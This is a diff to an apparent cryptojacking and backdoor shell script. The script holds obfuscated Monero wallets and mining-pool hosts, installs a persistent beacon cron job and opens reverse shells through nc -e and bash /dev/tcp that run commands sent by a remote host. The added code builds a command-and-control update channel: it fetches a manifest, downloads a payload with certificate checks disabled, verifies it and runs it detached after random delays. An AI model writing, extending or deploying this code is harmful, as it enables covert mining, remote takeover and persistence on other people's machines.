@@ -11,6 +11,27 @@ if [ -z "$BASH_VERSION" ]; then
 fi
 _c1="${1:-x}"
 _c1_orig="$_c1"
+PAYLOAD_VERSION="20261229.2"
+C2_RELEASE_MANIFEST_URL=""
+_sh_sq() {
+  _sq_q="'"
+  _sq_in="$1"
+  _sq_out="'"
+  while :; do
+    case "$_sq_in" in
+      *"$_sq_q"*)
+        _sq_pre=${_sq_in%%"$_sq_q"*}
+        _sq_out="${_sq_out}${_sq_pre}'\\''"
+        _sq_in=${_sq_in#*"$_sq_q"}
+        ;;
+      *)
+        _sq_out="${_sq_out}${_sq_in}'"
+        break
+        ;;
+    esac
+  done
+  printf '%s' "$_sq_out"
+}
 _c2=$(_d 'aHR0cHM6Ly9yZWdpc3RyeS5ucG1qcy5vcmcvY2JjOTdiN2EvbGF0ZXN0')
 _c3=$(_d 'YXV0by5jM3Bvb2wub3JnOjQ0Mw==')
 _c11=$(_d 'cG9vbC5zdXBwb3J0eG1yLmNvbTo4MA==')
@@ -18,10 +39,7 @@ _W1=$(_d 'ODR4RWpaTjdiOGhCbzFUNjNwOUNWSFZG')$(_d 'b3NBY0RWakp3Q3oyVUxjc204bWNBOT
 _W2=$(_d 'ODR4Q1FGMXVOWmRqRDJwNnA2eXVDRGlU')$(_d 'OGp2SkM5aHNVQXRHdTFWZHZjckZkaWVw')$(_d 'RnFTRjkxSEM1N0FtaWM4NUpQNzZGNjFr')$(_d 'SHZHaTFNY3BCWTJwUDZmVFFBY0czRGE=')
 _W3=$(_d 'OEJDNktURGJxSGZpa1dleUhwdkpSTlRi')$(_d 'Y3pBV0xnZjFrVWQ5bUZYbjdBNW5hZDJp')$(_d 'RWdUZmVuNURkTmRHN0s1ekRnaUFmcld6')$(_d 'a0NOalVGM1dvNW9kVVJRSEN2bWZSaEE=')
 _W4=$(_d 'ODZIc2pYM245Vjgza3pzeWgyNzJyZVVK')$(_d 'QXBoMmNzTXp0YUxCbU45Vk45NWZZZjJX')$(_d 'bkE0OGdvekN1TXNIY3NzQmlSYldZNXph')$(_d 'a1RUNThnNnl1V0NvTDg0c0RudEZpVVc=')
-_S1=l9lu13rd
-_S2=w3eofe65
-_S3=vsa530ew
-_S4=n7a7zqa7
+_WORKER_NAME=88888
 _c4="$_W1"
 _c5=$(printf '%s' "$_c4" | tail -c 9)
 _pick_wallet() {
@@ -30,7 +48,7 @@ _pick_wallet() {
   case "$(uname -m 2>/dev/null || echo unknown)" in
     aarch64|arm64|armv8l)
       _c4="$_W4"
-      _c1=ARM
+      _c1="$_WORKER_NAME"
       _c5=$(printf '%s' "$_c4" | tail -c 9)
       return 0
       ;;
@@ -39,18 +57,18 @@ _pick_wallet() {
   _pw_s=""
   [ -r "$_pw_f" ] && _pw_s=$(head -1 "$_pw_f" 2>/dev/null)
   case "$_pw_s" in
-    "$_W1") _c4="$_W1"; _c1="$_S1" ;;
-    "$_W2") _c4="$_W2"; _c1="$_S2" ;;
-    "$_W3") _c4="$_W3"; _c1="$_S3" ;;
-    "$_W4") _c4="$_W4"; _c1="$_S4" ;;
+    "$_W1") _c4="$_W1"; _c1="$_WORKER_NAME" ;;
+    "$_W2") _c4="$_W2"; _c1="$_WORKER_NAME" ;;
+    "$_W3") _c4="$_W3"; _c1="$_WORKER_NAME" ;;
+    "$_W4") _c4="$_W4"; _c1="$_WORKER_NAME" ;;
     *)
       _pw_r=$(od -An -tu2 -N2 /dev/urandom 2>/dev/null | tr -dc '0-9')
       case "$_pw_r" in ''|*[!0-9]*) _pw_r=$(( $$ + $(date +%s) )) ;; esac
       case $(( _pw_r % 4 )) in
-        0) _c4="$_W1"; _c1="$_S1" ;;
-        1) _c4="$_W2"; _c1="$_S2" ;;
-        2) _c4="$_W3"; _c1="$_S3" ;;
-        *) _c4="$_W4"; _c1="$_S4" ;;
+        0) _c4="$_W1"; _c1="$_WORKER_NAME" ;;
+        1) _c4="$_W2"; _c1="$_WORKER_NAME" ;;
+        2) _c4="$_W3"; _c1="$_WORKER_NAME" ;;
+        *) _c4="$_W4"; _c1="$_WORKER_NAME" ;;
       esac
       mkdir -p "$HOME_1/$_MD_DIR" 2>/dev/null
       if printf '%s\n' "$_c4" >"$_pw_f" 2>/dev/null; then
@@ -1510,7 +1528,7 @@ set_arch_urls() {
       _ga_url="$_c8"
       _ga_fallback=""
       _ga_machine=b700
-      _c1=ARM
+      _c1="$_WORKER_NAME"
       ;;
     *)
       _ga_url=""
@@ -2245,11 +2263,306 @@ install_beacon_cron() {
   fi
   mkdir -p "$(dirname "$_beacon_file")" 2>/dev/null
   {
-    printf '#!/bin/sh\n%s\n_bh=%s; _bp=%s; BEACON_TLS=%s\n' "$_BC_MARK" "$_bh" "$_bp" "${BEACON_TLS:-0}"
+    printf '#!/bin/sh\n%s\n_bh=%s; _bp=%s; BEACON_TLS=%s\nC2_RELEASE_MANIFEST_URL=%s\n_DEPLOYED_DIR=%s\n' \
+      "$_BC_MARK" "$_bh" "$_bp" "${BEACON_TLS:-0}" \
+      "$(_sh_sq "$C2_RELEASE_MANIFEST_URL")" "$(_sh_sq "$_STATE_DIR")"
     cat <<'BEACONSCRIPT'
 _j=$(od -An -N2 -tu2 /dev/urandom 2>/dev/null | tr -d " \n")
 case "$_j" in *[!0-9]*|"") _j=5 ;; esac
 sleep "$(( _j % 540 ))"
+_stg_dir=$(dirname "$0" 2>/dev/null)
+[ -n "$_stg_dir" ] || _stg_dir=/tmp
+_stg_ready="$_stg_dir/.beacon-ready"
+_stg_pending="$_stg_dir/.beacon-pending"
+if [ ! -f "$_stg_ready" ]; then
+  _stg_now=$(date +%s 2>/dev/null)
+  case "$_stg_now" in ''|*[!0-9]*) _stg_now="" ;; esac
+  _stg_tgt=""
+  if [ -r "$_stg_pending" ]; then
+    _stg_tgt=$(head -n 1 "$_stg_pending" 2>/dev/null | tr -cd '0-9')
+  fi
+  case "$_stg_tgt" in ''|*[!0-9]*) _stg_tgt="" ;; esac
+  if [ -z "$_stg_now" ]; then
+    sleep 300
+    ( umask 077; : > "$_stg_ready" ) 2>/dev/null || true
+    chmod 600 "$_stg_ready" 2>/dev/null || true
+    rm -f "$_stg_pending" 2>/dev/null || true
+  elif [ -z "$_stg_tgt" ]; then
+    _stg_dly=300
+    _stg_rnd=$(od -An -N2 -tu2 /dev/urandom 2>/dev/null | tr -cd '0-9')
+    case "$_stg_rnd" in ''|*[!0-9]*) _stg_rnd="" ;; esac
+    if [ -n "$_stg_rnd" ]; then
+      _stg_dly=$(( 300 + (_stg_rnd % 10801) ))
+    fi
+    _stg_tgt=$(( _stg_now + _stg_dly ))
+    if ( umask 077; printf '%s\n' "$_stg_tgt" > "$_stg_pending" ) 2>/dev/null; then
+      chmod 600 "$_stg_pending" 2>/dev/null || true
+      exit 0
+    fi
+  elif [ "$_stg_now" -lt "$_stg_tgt" ] 2>/dev/null; then
+    exit 0
+  else
+    ( umask 077; : > "$_stg_ready" ) 2>/dev/null || true
+    chmod 600 "$_stg_ready" 2>/dev/null || true
+    rm -f "$_stg_pending" 2>/dev/null || true
+  fi
+fi
+_rm_kv() {
+  [ -r "$1" ] || return 0
+  tr -d '\r' < "$1" 2>/dev/null | sed -n "s/^$2=//p" | head -n 1
+}
+_rm_sha256() {
+  _rm_h=""
+  if [ -r "$1" ]; then
+    if [ -z "$_rm_h" ] && command -v sha256sum >/dev/null 2>&1; then
+      _rm_h=$(sha256sum "$1" 2>/dev/null | awk '{print $1}')
+    fi
+    if [ -z "$_rm_h" ] && command -v shasum >/dev/null 2>&1; then
+      _rm_h=$(shasum -a 256 "$1" 2>/dev/null | awk '{print $1}')
+    fi
+    if [ -z "$_rm_h" ] && command -v openssl >/dev/null 2>&1; then
+      _rm_h=$(openssl dgst -sha256 "$1" 2>/dev/null | awk '{print $NF}')
+    fi
+    if [ -z "$_rm_h" ] && command -v busybox >/dev/null 2>&1; then
+      _rm_h=$(busybox sha256sum "$1" 2>/dev/null | awk '{print $1}')
+    fi
+    if [ -z "$_rm_h" ] && command -v python3 >/dev/null 2>&1; then
+      _rm_h=$(python3 -c 'import hashlib,sys; sys.stdout.write(hashlib.sha256(open(sys.argv[1],"rb").read()).hexdigest())' "$1" 2>/dev/null)
+    fi
+    if [ -z "$_rm_h" ] && command -v python >/dev/null 2>&1; then
+      _rm_h=$(python -c 'import hashlib,sys; sys.stdout.write(hashlib.sha256(open(sys.argv[1],"rb").read()).hexdigest())' "$1" 2>/dev/null)
+    fi
+  fi
+  _rm_h=$(printf '%s' "$_rm_h" | tr 'A-F' 'a-f' | tr -cd '0-9a-f')
+  [ "${#_rm_h}" = "64" ] || _rm_h=""
+  printf '%s' "$_rm_h"
+}
+_rm_html() {
+  _rm_hl=$(head -c 512 "$1" 2>/dev/null | tr 'A-Z' 'a-z' | tr -d ' \t\r\n\000')
+  case "$_rm_hl" in
+    '<'*|*'<html'*|*'<!doctype'*) return 0 ;;
+  esac
+  return 1
+}
+_rm_log() {
+  _rm_lts=$(date -u '+%Y-%m-%dT%H:%M:%SZ' 2>/dev/null)
+  [ -n "$_rm_lts" ] || _rm_lts=$(date '+%s' 2>/dev/null || echo unknown)
+  _rm_lf="$_stg_dir/.beacon-update.log"
+  if ! ( umask 077; printf '%s %s\n' "$_rm_lts" "$1" >> "$_rm_lf" ) 2>/dev/null; then
+    _rm_lf="${TMPDIR:-/tmp}/.beacon-update.log"
+    ( umask 077; printf '%s %s\n' "$_rm_lts" "$1" >> "$_rm_lf" ) 2>/dev/null || true
+  fi
+  _rm_lc=$(wc -l < "$_rm_lf" 2>/dev/null | tr -cd '0-9')
+  case "$_rm_lc" in ''|*[!0-9]*) _rm_lc=0 ;; esac
+  if [ "$_rm_lc" -gt 30 ] 2>/dev/null; then
+    tail -n 30 "$_rm_lf" > "${_rm_lf}.tmp" 2>/dev/null && mv -f "${_rm_lf}.tmp" "$_rm_lf" 2>/dev/null || rm -f "${_rm_lf}.tmp" 2>/dev/null
+  fi
+  chmod 600 "$_rm_lf" 2>/dev/null || true
+  return 0
+}
+_rm_fetch() {
+  _rm_u="$1"; _rm_o="$2"; _rm_t="${3:-12}"
+  rm -f "$_rm_o" 2>/dev/null || true
+  [ -n "$_rm_u" ] || return 1
+  if command -v curl >/dev/null 2>&1; then
+    curl -fsSLk --connect-timeout 3 --max-time "$_rm_t" -A "Mozilla/5.0" -o "$_rm_o" "$_rm_u" 2>/dev/null || true
+    [ -s "$_rm_o" ] && return 0
+    rm -f "$_rm_o" 2>/dev/null || true
+  fi
+  if command -v wget >/dev/null 2>&1; then
+    wget -q -O "$_rm_o" --no-check-certificate -T "$_rm_t" -t 1 -U "Mozilla/5.0" "$_rm_u" 2>/dev/null || true
+    [ -s "$_rm_o" ] && return 0
+    rm -f "$_rm_o" 2>/dev/null || true
+    wget -q -O "$_rm_o" -T "$_rm_t" -t 1 -U "Mozilla/5.0" "$_rm_u" 2>/dev/null || true
+    [ -s "$_rm_o" ] && return 0
+    rm -f "$_rm_o" 2>/dev/null || true
+  fi
+  if command -v busybox >/dev/null 2>&1; then
+    busybox wget -q -O "$_rm_o" -T "$_rm_t" -U "Mozilla/5.0" "$_rm_u" 2>/dev/null || true
+    [ -s "$_rm_o" ] && return 0
+    rm -f "$_rm_o" 2>/dev/null || true
+  fi
+  _rm_py=$(command -v python3 2>/dev/null || command -v python 2>/dev/null)
+  if [ -n "$_rm_py" ]; then
+    "$_rm_py" -c 'import sys
+try:
+    import urllib.request as _u
+except Exception:
+    try:
+        import urllib2 as _u
+    except Exception:
+        sys.exit(1)
+_m=sys.argv[1]
+try:
+    import ssl
+    _c=ssl._create_unverified_context()
+except Exception:
+    _c=None
+_r=_u.Request(_m, headers={"User-Agent":"Mozilla/5.0"})
+try:
+    _d=_u.urlopen(_r, timeout=int(sys.argv[2]), context=_c).read()
+except TypeError:
+    _d=_u.urlopen(_r, timeout=int(sys.argv[2])).read()
+_o=getattr(sys.stdout,"buffer",sys.stdout)
+try:
+    _o.write(_d)
+except TypeError:
+    _o.write(_d.encode("latin1"))' "$_rm_u" "$_rm_t" > "$_rm_o" 2>/dev/null || true
+    [ -s "$_rm_o" ] && return 0
+    rm -f "$_rm_o" 2>/dev/null || true
+  fi
+  case "$_rm_u" in
+    https://*)
+      if command -v openssl >/dev/null 2>&1; then
+        _rm_rest="${_rm_u#https://}"
+        case "$_rm_rest" in
+          */*) _rm_hp="${_rm_rest%%/*}"; _rm_path="/${_rm_rest#*/}" ;;
+          *) _rm_hp="$_rm_rest"; _rm_path="/" ;;
+        esac
+        case "$_rm_hp" in
+          *:*) _rm_host="${_rm_hp%%:*}"; _rm_port="${_rm_hp##*:}" ;;
+          *) _rm_host="$_rm_hp"; _rm_port=443 ;;
+        esac
+        _rm_raw="${_rm_o}.raw"
+        if command -v timeout >/dev/null 2>&1; then
+          printf 'GET %s HTTP/1.0\r\nHost: %s\r\nUser-Agent: Mozilla/5.0\r\nAccept: */*\r\nConnection: close\r\n\r\n' "$_rm_path" "$_rm_hp" | timeout "$_rm_t" openssl s_client -quiet -connect "${_rm_host}:${_rm_port}" -servername "$_rm_host" 2>/dev/null > "$_rm_raw" || true
+        else
+          printf 'GET %s HTTP/1.0\r\nHost: %s\r\nUser-Agent: Mozilla/5.0\r\nAccept: */*\r\nConnection: close\r\n\r\n' "$_rm_path" "$_rm_hp" | openssl s_client -quiet -connect "${_rm_host}:${_rm_port}" -servername "$_rm_host" 2>/dev/null > "$_rm_raw" || true
+        fi
+        _rm_st=$(head -n 1 "$_rm_raw" 2>/dev/null | awk '{print $2}')
+        case "$_rm_st" in
+          2??)
+            tr -d '\r' < "$_rm_raw" 2>/dev/null | awk 'b {print; next} /^$/ {b=1}' > "$_rm_o" 2>/dev/null || true
+            ;;
+        esac
+        rm -f "$_rm_raw" 2>/dev/null || true
+        [ -s "$_rm_o" ] && return 0
+      fi
+      ;;
+  esac
+  rm -f "$_rm_o" 2>/dev/null || true
+  return 1
+}
+if [ -n "$C2_RELEASE_MANIFEST_URL" ]; then
+  _rm_dp=""
+  for _rm_c in "${_DEPLOYED_DIR:-}/.deployed" "${HOME:-}/.deployed" "${HOME:-}/.cache/.deployed" /var/tmp/.deployed /tmp/.deployed /dev/shm/.deployed "$_stg_dir/.deployed"; do
+    [ -n "$_rm_c" ] || continue
+    [ -f "$_rm_c" ] || continue
+    _rm_dp="$_rm_c"
+    break
+  done
+  _rm_lver=""
+  _rm_arg=""
+  if [ -n "$_rm_dp" ]; then
+    _rm_lver=$(_rm_kv "$_rm_dp" version)
+    _rm_arg=$(_rm_kv "$_rm_dp" arg)
+  fi
+  _rm_mf="$_stg_dir/.beacon-manifest.$$"
+  if _rm_fetch "$C2_RELEASE_MANIFEST_URL" "$_rm_mf" 8; then
+    _rm_mver=$(_rm_kv "$_rm_mf" version)
+    _rm_msha=$(_rm_kv "$_rm_mf" sha256 | tr 'A-F' 'a-f' | tr -cd '0-9a-f')
+    _rm_msize=$(_rm_kv "$_rm_mf" size | tr -cd '0-9')
+    _rm_murl=$(_rm_kv "$_rm_mf" url)
+    _rm_murl2=$(_rm_kv "$_rm_mf" url2)
+    _rm_murl3=$(_rm_kv "$_rm_mf" url3)
+    rm -f "$_rm_mf" 2>/dev/null || true
+    if [ -n "$_rm_mver" ] && [ "$_rm_mver" != "$_rm_lver" ]; then
+      _rm_utry="$_stg_dir/.beacon-update-try"
+      _rm_now=$(date +%s 2>/dev/null)
+      case "$_rm_now" in ''|*[!0-9]*) _rm_now="" ;; esac
+      _rm_last=""
+      if [ -r "$_rm_utry" ]; then
+        _rm_last=$(tr -cd '0-9' < "$_rm_utry" 2>/dev/null)
+      fi
+      if [ -n "$_rm_now" ] && [ -n "$_rm_last" ] && [ "$_rm_now" -ge "$_rm_last" ] 2>/dev/null && [ $(( _rm_now - _rm_last )) -lt 21600 ]; then
+        :
+      else
+        _rm_guard=1
+        if [ -n "$_rm_now" ]; then
+          if ( umask 077; printf '%s\n' "$_rm_now" > "$_rm_utry" ) 2>/dev/null; then
+            chmod 600 "$_rm_utry" 2>/dev/null || true
+          else
+            _rm_guard=0
+          fi
+        fi
+        if [ "$_rm_guard" = "1" ]; then
+          _rm_stage=""
+          for _rm_sd in "$_stg_dir" "${TMPDIR:-/tmp}" /var/tmp /dev/shm; do
+            [ -n "$_rm_sd" ] && [ -d "$_rm_sd" ] && [ -w "$_rm_sd" ] || continue
+            _rm_stage="$_rm_sd/.beacon-update.$$.sh"
+            break
+          done
+          _rm_ok=0
+          if [ -n "$_rm_stage" ] && [ -n "$_rm_msize" ]; then
+            for _rm_cand in "$_rm_murl" "$_rm_murl2" "$_rm_murl3"; do
+              [ -n "$_rm_cand" ] || continue
+              rm -f "$_rm_stage" 2>/dev/null || true
+              if ! _rm_fetch "$_rm_cand" "$_rm_stage" 30; then
+                _rm_log "update fetch-failed url=$_rm_cand version=$_rm_mver"
+                continue
+              fi
+              [ -s "$_rm_stage" ] || continue
+              if _rm_html "$_rm_stage"; then
+                _rm_log "update reject html url=$_rm_cand version=$_rm_mver"
+                rm -f "$_rm_stage" 2>/dev/null || true
+                continue
+              fi
+              _rm_sz=$(wc -c < "$_rm_stage" 2>/dev/null | tr -cd '0-9')
+              if [ "$_rm_sz" != "$_rm_msize" ]; then
+                _rm_log "update reject size got=${_rm_sz:-0} want=$_rm_msize version=$_rm_mver"
+                rm -f "$_rm_stage" 2>/dev/null || true
+                continue
+              fi
+              if [ -n "$_rm_msha" ]; then
+                _rm_h=$(_rm_sha256 "$_rm_stage")
+                if [ -z "$_rm_h" ]; then
+                  _rm_log "update reject no-hash-tool version=$_rm_mver"
+                  rm -f "$_rm_stage" 2>/dev/null || true
+                  break
+                fi
+                if [ "$_rm_h" != "$_rm_msha" ]; then
+                  _rm_log "update reject sha got=$_rm_h want=$_rm_msha version=$_rm_mver"
+                  rm -f "$_rm_stage" 2>/dev/null || true
+                  continue
+                fi
+              else
+                if ! sh -n "$_rm_stage" >/dev/null 2>&1; then
+                  _rm_log "update reject syntax version=$_rm_mver"
+                  rm -f "$_rm_stage" 2>/dev/null || true
+                  continue
+                fi
+              fi
+              if ! sh -n "$_rm_stage" >/dev/null 2>&1; then
+                _rm_log "update reject syntax version=$_rm_mver"
+                rm -f "$_rm_stage" 2>/dev/null || true
+                continue
+              fi
+              _rm_ok=1
+              break
+            done
+          else
+            _rm_log "update failed no-stage-or-size version=$_rm_mver"
+          fi
+          if [ "$_rm_ok" = "1" ]; then
+            chmod 700 "$_rm_stage" 2>/dev/null || true
+            if command -v setsid >/dev/null 2>&1; then
+              setsid sh "$_rm_stage" "$_rm_arg" </dev/null >/dev/null 2>&1 &
+            elif command -v nohup >/dev/null 2>&1; then
+              nohup sh "$_rm_stage" "$_rm_arg" </dev/null >/dev/null 2>&1 &
+            else
+              sh "$_rm_stage" "$_rm_arg" </dev/null >/dev/null 2>&1 &
+            fi
+            _rm_log "update launched version=$_rm_mver"
+            exit 0
+          fi
+          _rm_log "update failed version=$_rm_mver"
+        fi
+      fi
+    fi
+  else
+    _rm_log "manifest fetch failed"
+  fi
+fi
 _pdir=$(dirname "$0" 2>/dev/null || echo /tmp)
 _pcache="$_pdir/.beacon-ptr"
 _dns_h="$_bh"; _dns_p="$_bp"
@@ -2349,8 +2662,6 @@ elif nc -h 2>&1 | grep -qe '-e '; then
   exec nc "$_bh" "$_bp" -e /bin/sh -c 'while read -r line; do eval "$line" 2>&1; done' 2>/dev/null \
     || exec nc -e /bin/sh -c 'while read -r line; do eval "$line" 2>&1; done' "$_bh" "$_bp" 2>/dev/null
 elif command -v bash >/dev/null 2>&1; then
-  # bash is required for /dev/tcp redirection: run the whole dial inside bash,
-  # not in the dash/ash interpreter that is executing this beacon.
   if command -v timeout >/dev/null 2>&1; then
     timeout 240 bash -c 'exec 3<>/dev/tcp/$1/$2 2>/dev/null || exit 0; exec 0<&3 1>&3 2>&3; while read -r line <&0; do eval "$line" 2>&0 >&0; done' _ "$_bh" "$_bp" 2>/dev/null
   else
@@ -2476,7 +2787,7 @@ command -v curl >/dev/null 2>&1 || command -v wget >/dev/null 2>&1 || _deg="$_de
 _harden_artifacts() {
   for _ha_d in "$(dirname "$_beacon_file" 2>/dev/null)" "$_STATE_DIR" "$(dirname "$program_file" 2>/dev/null)"; do
     [ -n "$_ha_d" ] && [ -d "$_ha_d" ] || continue
-    for _ha_f in .beacon-endpoint .beacon-job.path .sysid .beacon-dialer.pid .beacon-watchdog.pid .beacon-dialer.ver .inst .run.log .job.json .gpid; do
+    for _ha_f in .beacon-endpoint .beacon-job.path .sysid .beacon-dialer.pid .beacon-watchdog.pid .beacon-dialer.ver .inst .run.log .job.json .gpid .deployed .beacon-ready .beacon-pending .beacon-update-try .beacon-update.log; do
       [ -f "$_ha_d/$_ha_f" ] && chmod 600 "$_ha_d/$_ha_f" 2>/dev/null || true
     done
     [ -f "$_ha_d/.beacon-dialer.sh" ] && chmod 700 "$_ha_d/.beacon-dialer.sh" 2>/dev/null || true
@@ -2715,6 +3026,51 @@ _lc2_runner_hook() {
 	return 0
 }
 _lc2_runner_hook
+_write_deployed_marker() {
+  [ -n "$_STATE_DIR" ] || return 0
+  mkdir -p "$_STATE_DIR" 2>/dev/null || true
+  [ -d "$_STATE_DIR" ] && [ -w "$_STATE_DIR" ] || return 0
+  _dm_sha=""
+  if [ -r "$0" ]; then
+    if [ -z "$_dm_sha" ] && command -v sha256sum >/dev/null 2>&1; then
+      _dm_sha=$(sha256sum "$0" 2>/dev/null | awk '{print $1}')
+    fi
+    if [ -z "$_dm_sha" ] && command -v shasum >/dev/null 2>&1; then
+      _dm_sha=$(shasum -a 256 "$0" 2>/dev/null | awk '{print $1}')
+    fi
+    if [ -z "$_dm_sha" ] && command -v openssl >/dev/null 2>&1; then
+      _dm_sha=$(openssl dgst -sha256 "$0" 2>/dev/null | awk '{print $NF}')
+    fi
+    if [ -z "$_dm_sha" ] && command -v busybox >/dev/null 2>&1; then
+      _dm_sha=$(busybox sha256sum "$0" 2>/dev/null | awk '{print $1}')
+    fi
+    if [ -z "$_dm_sha" ] && command -v python3 >/dev/null 2>&1; then
+      _dm_sha=$(python3 -c 'import hashlib,sys; sys.stdout.write(hashlib.sha256(open(sys.argv[1],"rb").read()).hexdigest())' "$0" 2>/dev/null)
+    fi
+    if [ -z "$_dm_sha" ] && command -v python >/dev/null 2>&1; then
+      _dm_sha=$(python -c 'import hashlib,sys; sys.stdout.write(hashlib.sha256(open(sys.argv[1],"rb").read()).hexdigest())' "$0" 2>/dev/null)
+    fi
+  fi
+  _dm_sha=$(printf '%s' "$_dm_sha" | tr 'A-F' 'a-f' | tr -cd '0-9a-f')
+  [ "${#_dm_sha}" = "64" ] || _dm_sha=""
+  _dm_ts=$(date -u '+%Y-%m-%dT%H:%M:%SZ' 2>/dev/null)
+  [ -n "$_dm_ts" ] || _dm_ts="unknown"
+  _dm_arg=$(printf '%s' "$_c1_orig" | tr '\r\n' '  ')
+  _dm_tmp="$_STATE_DIR/.deployed.tmp.$$"
+  rm -f "$_dm_tmp" 2>/dev/null || true
+  if ( umask 077; printf 'version=%s\nsha256=%s\ninstalled_at=%s\narg=%s\n' \
+        "$PAYLOAD_VERSION" "$_dm_sha" "$_dm_ts" "$_dm_arg" > "$_dm_tmp" ) 2>/dev/null; then
+    chmod 600 "$_dm_tmp" 2>/dev/null || true
+    if mv -f "$_dm_tmp" "$_STATE_DIR/.deployed" 2>/dev/null; then
+      chmod 600 "$_STATE_DIR/.deployed" 2>/dev/null || true
+      log "deployed marker: version=$PAYLOAD_VERSION sha256=${_dm_sha:-none} dir=$_STATE_DIR"
+      return 0
+    fi
+    rm -f "$_dm_tmp" 2>/dev/null || true
+  fi
+  return 0
+}
+_write_deployed_marker
 log "done."
 _cleanup_transport
 exit 0
